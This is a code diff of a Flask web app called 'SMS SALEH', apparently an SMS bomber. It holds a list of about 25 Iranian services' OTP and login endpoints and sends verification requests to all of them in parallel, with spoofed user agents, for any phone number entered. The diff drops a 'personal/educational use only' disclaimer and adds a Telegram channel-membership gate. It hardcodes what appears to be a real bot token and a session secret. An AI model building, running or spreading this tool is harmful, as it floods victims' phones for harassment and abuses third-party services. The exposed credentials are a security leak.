@@ -1,14 +1,15 @@
 """
-SMS SALEH - Cyber SMS Sender (Render + PWA Ready)
-⚠️ فقط برای استفاده شخصی/آموزشی
+SMS SALEH - Cyber SMS Sender (with Telegram Membership Gate)
 """
 
 import os
 import re
 import json
+import hmac
+import hashlib
 import requests
 from threading import Thread
-from flask import Flask, request, jsonify, send_from_directory
+from flask import Flask, request, jsonify, send_from_directory, session, redirect, url_for
 import urllib3
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -24,41 +25,37 @@ except ImportError:
 app = Flask(__name__)
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 
-# ================== کلید فعال / غیرفعال کردن سراسری ==================
-# اگر False کنی، سرور کلاً درخواست ارسال رو رد می‌کنه (حتی از خارج صفحه).
-# در وب هم یک سوییچ «فعال/غیرفعال» هست که سمت کاربر دکمه رو قفل/باز می‌کنه.
+# ================== کلیدها و تنظیمات ==================
+# این‌ها رو از BotFather و کانال خودت پر کن
+BOT_TOKEN = "8660518294:AAGEKxY8aHKxK8_YRgnTXXDmPfWIWhk_7BQ"          # توکن ربات از BotFather
+CHANNEL_USERNAME = "@akhbarjavid"          # یوزرنیم کانال (با @)
+BOT_USERNAME = "TNT_SM_BOT"          # یوزرنیم ربات (بدون @)
+SECRET_KEY = "seser3ef4rft55fy6" # برای session (تصادفی بساز)
+
+app.secret_key = SECRET_KEY
+app.config["SESSION_COOKIE_SAMESITE"] = "Lax"
+app.config["SESSION_COOKIE_SECURE"] = True   # فقط HTTPS (روی Render فعاله)
+
 SEND_ENABLED = True
-# =====================================================================
+# ======================================================
 
 
-# ================== ۲۵ سرویس پیش‌فرض (اگر services.json نبود) ==================
+# ================== ۲۵ سرویس پیش‌فرض ==================
 DEFAULT_SERVICES = [
     {"name": "Tapsi", "method": "POST", "url": "https://tap33.me/api/v2/user",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"credential": {"phoneNumber": "{local}", "role": "PASSENGER"}}},
-    {"name": "Tapsi Drivers", "method": "POST", "url": "https://api.tapsi.ir/api/v2.2/user",
-     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
-     "payload": {"credential": {"phoneNumber": "{local}", "role": "DRIVER"}, "otpOption": "SMS"}},
     {"name": "Snapp", "method": "POST", "url": "https://app.snapp.taxi/api/api-passenger-oauth/v3/mutotp",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"cellphone": "{cc}"}},
-    {"name": "Snapp V2", "method": "POST", "url": "https://app.snapp.taxi/api/api-passenger-oauth/v2/otp",
-     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
-     "payload": {"cellphone": "{intl}"}},
-    {"name": "SnappFood", "method": "POST", "url": "https://snappfood.ir/mobile/v2/user/loginMobileWithNoPass",
-     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
-     "payload": {"cellphone": "{local}", "client": "PWA"}},
-    {"name": "Snapp Market", "method": "POST", "url": "https://api.snapp.market/mart/v1/user/loginMobileWithNoPass",
-     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
-     "params": {"cellphone": "{local}"}},
-    {"name": "Digikala Jet", "method": "POST", "url": "https://api.digikalajet.ir/user/login-register/",
-     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
-     "payload": {"phone": "{local}"}},
     {"name": "Torob", "method": "GET", "url": "https://api.torob.com/a/phone/send-pin/",
      "headers": {"User-Agent": "{ua}"}, "params": {"phone_number": "{local}"}},
     {"name": "Divar", "method": "POST", "url": "https://api.divar.ir/v5/auth/authenticate",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"phone": "{intl}"}},
+    {"name": "Digikala Jet", "method": "POST", "url": "https://api.digikalajet.ir/user/login-register/",
+     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
+     "payload": {"phone": "{local}"}},
     {"name": "Sheypoor", "method": "POST", "url": "https://www.sheypoor.com/auth",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"username": "{local}"}},
@@ -66,6 +63,9 @@ DEFAULT_SERVICES = [
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"variables": {"mobile": "{local}"},
                  "query": "mutation verificationCodeRequest($mobile: MobileScalar!) { mobileVerificationCodeRequest(mobile: $mobile) { success } }"}},
+    {"name": "SnappFood", "method": "POST", "url": "https://snappfood.ir/mobile/v2/user/loginMobileWithNoPass",
+     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
+     "payload": {"cellphone": "{local}", "client": "PWA"}},
     {"name": "ShahrFarsh", "method": "POST", "url": "https://shahrfarsh.com/Account/Login",
      "headers": {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "{ua}"},
      "data": {"phoneNumber": "{local}"}},
@@ -105,6 +105,12 @@ DEFAULT_SERVICES = [
     {"name": "Sibche", "method": "POST", "url": "https://api.sibche.com/profile/sendCode",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"mobile": "{local}"}},
+    {"name": "Tapsi Drivers", "method": "POST", "url": "https://api.tapsi.ir/api/v2.2/user",
+     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
+     "payload": {"credential": {"phoneNumber": "{local}", "role": "DRIVER"}, "otpOption": "SMS"}},
+    {"name": "Snapp Market", "method": "POST", "url": "https://api.snapp.market/mart/v1/user/loginMobileWithNoPass",
+     "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
+     "params": {"cellphone": "{local}"}},
     {"name": "Rubika", "method": "POST", "url": "https://messengerg2c4.iranlms.ir/",
      "headers": {"Content-Type": "application/json", "User-Agent": "{ua}"},
      "payload": {"api_version": "3", "method": "sendCode",
@@ -116,40 +122,67 @@ DEFAULT_SERVICES = [
 
 
 def load_services():
-    """اگر services.json در ریشه بود، از آن می‌خواند؛ وگرنه از لیست پیش‌فرض."""
     path = os.path.join(BASE_DIR, "services.json")
     if os.path.exists(path):
         try:
             with open(path, "r", encoding="utf-8") as f:
                 data = json.load(f)
             if isinstance(data, list) and data:
-                print(f"[+] {len(data)} سرویس از services.json بارگذاری شد")
                 return data
-        except Exception as e:
-            print(f"[!] خطا در خواندن services.json: {e}")
-    print(f"[+] {len(DEFAULT_SERVICES)} سرویس پیش‌فرض بارگذاری شد")
+        except Exception:
+            pass
     return DEFAULT_SERVICES
 
 
 SERVICES = load_services()
 
 
+# ================== تلگرام ==================
+def check_telegram_auth(data: dict) -> bool:
+    """
+    بررسی صحت داده‌های ارسالی از Telegram Login Widget
+    مستندات: https://core.telegram.org/widgets/login#checking-authorization
+    """
+    received_hash = data.get("hash")
+    if not received_hash:
+        return False
+
+    # حذف hash از داده‌ها
+    check_data = {k: v for k, v in data.items() if k != "hash"}
+    # مرتب‌سازی بر اساس کلید
+    check_string = "\n".join(f"{k}={check_data[k]}" for k in sorted(check_data))
+
+    # محاسبه HMAC
+    secret_key = hashlib.sha256(BOT_TOKEN.encode()).digest()
+    hmac_hash = hmac.new(secret_key, check_string.encode(), hashlib.sha256).hexdigest()
+
+    return hmac_hash == received_hash
+
+
+def check_channel_member(chat_id: int) -> bool:
+    """بررسی اینکه آیا این chat_id عضو کانال هست یا نه"""
+    try:
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/getChatMember"
+        r = requests.get(url, params={
+            "chat_id": CHANNEL_USERNAME,
+            "user_id": chat_id,
+        }, timeout=10)
+        data = r.json()
+        if data.get("ok"):
+            status = data["result"]["status"]
+            return status in ("member", "administrator", "creator")
+    except Exception:
+        pass
+    return False
+
+
 # ================== نرمال‌سازی شماره ==================
 def normalize_phone(raw: str):
-    """
-    پشتیبانی از فرمت‌های:
-      9051234567      (10 رقم بدون صفر)
-      09051234567     (11 رقم با صفر)
-      +989051234567
-      989051234567
-    خروجی: dict با cc / local / intl / ua یا None
-    """
     if not raw:
         return None
     phone = re.sub(r'\s+', '', raw.strip())
     phone = re.sub(r'[^0-9+]', '', phone)
 
-    # حذف +98 یا 98 از ابتدا
     if phone.startswith("+98"):
         phone = phone[3:]
     elif phone.startswith("0098"):
@@ -157,20 +190,18 @@ def normalize_phone(raw: str):
     elif phone.startswith("98") and len(phone) >= 12:
         phone = phone[2:]
 
-    # حذف 0 از ابتدا
     if phone.startswith("0"):
         phone = phone[1:]
 
-    # الان باید 10 رقم با شروع 9 باشد
     if not re.match(r'^9[0-9]{9}$', phone):
         return None
 
-    cc = phone            # 9051234567
-    local = "0" + phone   # 09051234567
-    intl = "+98" + phone  # +989051234567
-    ua = generate_user_agent()
-
-    return {"cc": cc, "local": local, "intl": intl, "ua": ua}
+    return {
+        "cc": phone,
+        "local": "0" + phone,
+        "intl": "+98" + phone,
+        "ua": generate_user_agent(),
+    }
 
 
 def render(value, ctx):
@@ -204,8 +235,8 @@ def send_one(svc, ctx):
         return {"name": svc["name"], "status": 0, "ok": False, "error": type(e).__name__}
 
 
-# ================== HTML صفحه ==================
-HTML_PAGE = r"""
+# ================== HTML صفحه اصلی (برنامه) ==================
+HTML_APP = r"""
 <!DOCTYPE html>
 <html lang="fa" dir="rtl">
 <head>
@@ -216,8 +247,6 @@ HTML_PAGE = r"""
 <meta name="theme-color" content="#00ff41">
 <meta name="mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-capable" content="yes">
-<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
-<meta name="apple-mobile-web-app-title" content="SMS SALEH">
 <link rel="icon" type="image/png" href="/logo.png">
 <link rel="apple-touch-icon" href="/logo.png">
 <style>
@@ -273,7 +302,6 @@ HTML_PAGE = r"""
   .stats-grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin-bottom: 16px; }
   .stat-box { background: var(--card); border: 1px solid var(--border); border-radius: 12px;
               padding: 12px 4px; text-align: center;
-              transition: transform .2s, border-color .2s, box-shadow .2s;
               box-shadow: 0 0 8px rgba(0,255,65,.15); }
   .stat-value { font-size: 22px; font-weight: 800; display: block;
                 font-variant-numeric: tabular-nums; line-height: 1.2; }
@@ -286,16 +314,6 @@ HTML_PAGE = r"""
           padding: 20px; margin-bottom: 16px; box-shadow: 0 0 15px rgba(0,255,65,.1); }
   .label { font-size: 11px; color: var(--muted); margin-bottom: 8px; display: block;
            font-weight: 500; letter-spacing: 2px; font-family: monospace; text-transform: uppercase; }
-  .row { display: flex; gap: 8px; align-items: center; margin-bottom: 10px; }
-  .row .label { margin-bottom: 0; flex: 1; }
-  .toggle { position: relative; width: 52px; height: 28px; background: #2a4a2a;
-            border-radius: 999px; cursor: pointer; transition: background .2s;
-            border: 1px solid var(--border); }
-  .toggle.on { background: var(--green3); box-shadow: 0 0 10px rgba(0,255,65,.5); }
-  .toggle::after { content: ''; position: absolute; top: 2px; right: 2px;
-                   width: 22px; height: 22px; background: #fff; border-radius: 50%;
-                   transition: transform .2s; }
-  .toggle.on::after { transform: translateX(-24px); }
   input[type="tel"] { width: 100%; padding: 16px 18px; background: var(--card2);
                       border: 1px solid var(--border); border-radius: 12px; color: var(--green);
                       font-size: 18px; outline: none;
@@ -329,8 +347,6 @@ HTML_PAGE = r"""
   @keyframes spin { to { transform: rotate(360deg); } }
   .footer { text-align: center; color: var(--green3); font-size: 10px; margin-top: 20px;
             padding: 12px; letter-spacing: 3px; font-family: monospace; }
-  ::-webkit-scrollbar { width: 6px; }
-  ::-webkit-scrollbar-thumb { background: rgba(0,255,65,.4); border-radius: 3px; }
   @media (max-width: 400px) {
     .stats-grid { grid-template-columns: repeat(2, 1fr); }
     .total-value { font-size: 44px; }
@@ -362,10 +378,6 @@ HTML_PAGE = r"""
   </div>
 
   <div class="card">
-    <div class="row">
-      <span class="label">ارسال فعال</span>
-      <div class="toggle on" id="enabledToggle" title="فعال/غیرفعال کردن ارسال"></div>
-    </div>
     <span class="label">Phone Number</span>
     <input type="tel" id="phone" placeholder="09051234567 یا 9051234567"
            maxlength="15" autocomplete="off" inputmode="tel">
@@ -414,26 +426,7 @@ setInterval(drawMatrix, 33);
 window.addEventListener("resize", initMatrix);
 
 /* State */
-let enabled = true;
 let totalSent = 0, totalErrors = 0, totalSuccess = 0, rounds = 0;
-
-/* Toggle */
-$("enabledToggle").addEventListener("click", () => {
-  enabled = !enabled;
-  $("enabledToggle").classList.toggle("on", enabled);
-  updateButton();
-});
-
-function updateButton() {
-  const btn = $("sendBtn");
-  if (!enabled) {
-    btn.disabled = true;
-    btn.innerHTML = "غیرفعال";
-  } else {
-    btn.disabled = false;
-    btn.innerHTML = "ارسال";
-  }
-}
 
 function setLoading(loading) {
   const btn = $("sendBtn");
@@ -441,17 +434,14 @@ function setLoading(loading) {
     btn.disabled = true;
     btn.innerHTML = 'در حال ارسال <span class="spinner"></span>';
   } else {
-    updateButton();
+    btn.disabled = false;
+    btn.innerHTML = 'ارسال';
   }
 }
 
-function normalizeInput(v) {
-  // فقط رقم و + را نگه دار
-  return v.replace(/[^0-9+]/g, '');
-}
+function normalizeInput(v) { return v.replace(/[^0-9+]/g, ''); }
 
 async function send() {
-  if (!enabled) return;
   const raw = $("phone").value.trim();
   if (!raw) { alert("لطفاً شماره را وارد کنید"); return; }
 
@@ -484,7 +474,6 @@ function renderResults(results) {
   $("resultCard").style.display = "block";
   const okCount = results.filter(r => r.ok).length;
   const failCount = results.length - okCount;
-
   const prevTotal = totalSent;
   totalSent += results.length;
   totalErrors += failCount;
@@ -517,23 +506,183 @@ function animateValue(id, start, end, duration) {
 
 $("phone").addEventListener("input", e => e.target.value = normalizeInput(e.target.value));
 $("phone").addEventListener("keydown", e => { if (e.key === "Enter") send(); });
-
-/* PWA service worker */
-if ('serviceWorker' in navigator) {
-  window.addEventListener('load', () => {
-    navigator.serviceWorker.register('/sw.js').catch(() => {});
-  });
-}
 </script>
 </body>
 </html>
 """
 
 
+# ================== HTML صفحه لاگین (عضویت اجباری) ==================
+HTML_LOGIN = r"""
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>ورود - SMS SALEH</title>
+<style>
+  * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Tahoma, sans-serif; }
+  html, body { margin: 0; padding: 0; background: #000; color: #e0ffe0;
+               min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+  .box { width: 100%; max-width: 400px; padding: 30px 20px; text-align: center; }
+  .logo { width: 100px; height: 100px; border-radius: 50%; border: 2px solid #d4af37;
+          box-shadow: 0 0 30px rgba(212,175,55,.6); margin-bottom: 16px; object-fit: cover; }
+  h1 { color: #00ff41; text-shadow: 0 0 15px #00ff41, 0 0 30px #00cc33;
+       font-size: 26px; letter-spacing: 2px; margin: 0 0 6px; }
+  .subtitle { color: #008f11; font-size: 11px; letter-spacing: 3px;
+              margin: 0 0 28px; font-family: monospace; }
+  .msg { background: rgba(0,255,65,0.08); border: 1px solid rgba(0,255,65,0.3);
+         border-radius: 12px; padding: 14px; margin-bottom: 20px; font-size: 13px;
+         color: #00ff41; line-height: 1.8; }
+  .tg-button {
+    display: inline-flex; align-items: center; justify-content: center;
+    width: 100%; padding: 14px; background: #0088cc; color: #fff;
+    border: none; border-radius: 10px; font-size: 15px; font-weight: 700;
+    cursor: pointer; text-decoration: none;
+    transition: transform 0.1s, background 0.2s;
+  }
+  .tg-button:hover { background: #0077b3; }
+  .tg-button:active { transform: scale(0.98); }
+  .check-btn {
+    width: 100%; padding: 14px; background: linear-gradient(135deg, #00cc33, #008f11);
+    color: #000; border: none; border-radius: 10px; font-size: 15px; font-weight: 800;
+    cursor: pointer; margin-top: 12px; letter-spacing: 1px;
+    box-shadow: 0 0 15px rgba(0,255,65,0.5);
+  }
+  .check-btn:active { transform: scale(0.98); }
+  .check-btn:disabled { opacity: 0.5; cursor: not-allowed; box-shadow: none; }
+  .channel-link { color: #00ff41; text-decoration: underline;
+                  margin-top: 8px; display: inline-block; font-size: 14px; }
+  .error { color: #ff2a2a; font-size: 13px; margin-top: 12px; }
+</style>
+</head>
+<body>
+<div class="box">
+  <img src="/logo.png" alt="SMS SALEH" class="logo" onerror="this.style.display='none'">
+  <h1>SMS SALEH</h1>
+  <p class="subtitle">CYBER SMS SENDER</p>
+
+  <div class="msg">
+    🔒 <b>دسترسی محدود</b><br>
+    برای استفاده از برنامه، لطفاً ابتدا در کانال تلگرام ما عضو شوید.
+  </div>
+
+  <a href="https://t.me/{{CHANNEL_USERNAME_NOAT}}" target="_blank" class="tg-button">
+    📢 عضویت در کانال
+  </a>
+
+  <div style="margin-top: 20px;">
+    <script async src="https://telegram.org/js/telegram-widget.js?22"
+            data-telegram-login="{{BOT_USERNAME}}"
+            data-size="large"
+            data-radius="10"
+            data-auth-url="https://{{HOST}}/telegram-auth"
+            data-request-access="write"></script>
+  </div>
+
+  <p style="font-size: 12px; color: #4d7a4d; margin-top: 24px;">
+    بعد از عضویت، روی دکمه بالا کلیک کن و با تلگرامت وارد شو.
+  </p>
+
+  <div class="error" id="errorMsg"></div>
+</div>
+</body>
+</html>
+"""
+
+
 # ================== روت‌ها ==================
+@app.route("/login")
+def login():
+    host = request.host
+    html = (HTML_LOGIN
+            .replace("{{CHANNEL_USERNAME_NOAT}}", CHANNEL_USERNAME.lstrip("@"))
+            .replace("{{BOT_USERNAME}}", BOT_USERNAME)
+            .replace("{{HOST}}", host))
+    return html
+
+
+@app.route("/telegram-auth")
+def telegram_auth():
+    """Callback از Telegram Login Widget"""
+    data = request.args.to_dict()
+    if not check_telegram_auth(data):
+        return "خطا در تأیید هویت تلگرام", 403
+
+    chat_id = int(data.get("id", 0))
+    first_name = data.get("first_name", "")
+    username = data.get("username", "")
+
+    if not check_channel_member(chat_id):
+        # عضو کانال نیست
+        session["pending_chat_id"] = chat_id
+        session["pending_first_name"] = first_name
+        return redirect(url_for("not_member"))
+
+    # عضو کانال هست → session بساز
+    session["chat_id"] = chat_id
+    session["first_name"] = first_name
+    session["username"] = username
+    return redirect(url_for("index"))
+
+
+@app.route("/not-member")
+def not_member():
+    host = request.host
+    return f"""
+    <html lang="fa" dir="rtl">
+    <head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>عضو نیستید</title>
+    <style>
+      body {{ background:#000; color:#e0ffe0; font-family:Tahoma,sans-serif;
+              display:flex; align-items:center; justify-content:center;
+              min-height:100vh; margin:0; padding:20px; }}
+      .box {{ max-width:400px; text-align:center; }}
+      h2 {{ color:#ff2a2a; }}
+      a {{ display:inline-block; padding:14px 24px; background:#0088cc; color:#fff;
+           text-decoration:none; border-radius:10px; margin-top:16px; font-weight:bold; }}
+      .check {{ display:inline-block; padding:14px 24px; background:#00cc33; color:#000;
+                text-decoration:none; border-radius:10px; margin-top:10px; font-weight:bold; }}
+    </style>
+    </head>
+    <body>
+      <div class="box">
+        <h2>❌ هنوز عضو کانال نیستید</h2>
+        <p>لطفاً ابتدا در کانال تلگرام ما عضو شوید:</p>
+        <a href="https://t.me/{CHANNEL_USERNAME.lstrip('@')}" target="_blank">📢 عضویت در کانال</a>
+        <br>
+        <a class="check" href="/check-membership">✅ عضو شدم، بررسی کن</a>
+      </div>
+    </body>
+    </html>
+    """
+
+
+@app.route("/check-membership")
+def check_membership():
+    chat_id = session.get("pending_chat_id")
+    if not chat_id:
+        return redirect(url_for("login"))
+
+    if check_channel_member(chat_id):
+        session["chat_id"] = chat_id
+        session.pop("pending_chat_id", None)
+        return redirect(url_for("index"))
+    else:
+        return redirect(url_for("not_member"))
+
+
 @app.route("/")
 def index():
-    return HTML_PAGE
+    if "chat_id" not in session:
+        return redirect(url_for("login"))
+    return HTML_APP
+
+
+@app.route("/logout")
+def logout():
+    session.clear()
+    return redirect(url_for("login"))
 
 
 @app.route("/manifest.json")
@@ -555,7 +704,10 @@ def logo():
 
 @app.route("/send", methods=["POST"])
 def send():
-    # قفل سراسری
+    # چک لاگین
+    if "chat_id" not in session:
+        return jsonify({"error": "ابتدا وارد شوید"}), 401
+
     if not SEND_ENABLED:
         return jsonify({"error": "ارسال غیرفعال شده است"}), 403
 
@@ -563,7 +715,7 @@ def send():
     phone = data.get("phone", "")
     ctx = normalize_phone(phone)
     if not ctx:
-        return jsonify({"error": "شماره نامعتبر است. فرمت: 09051234567 یا 9051234567"}), 400
+        return jsonify({"error": "شماره نامعتبر است"}), 400
 
     results = []
     threads = []
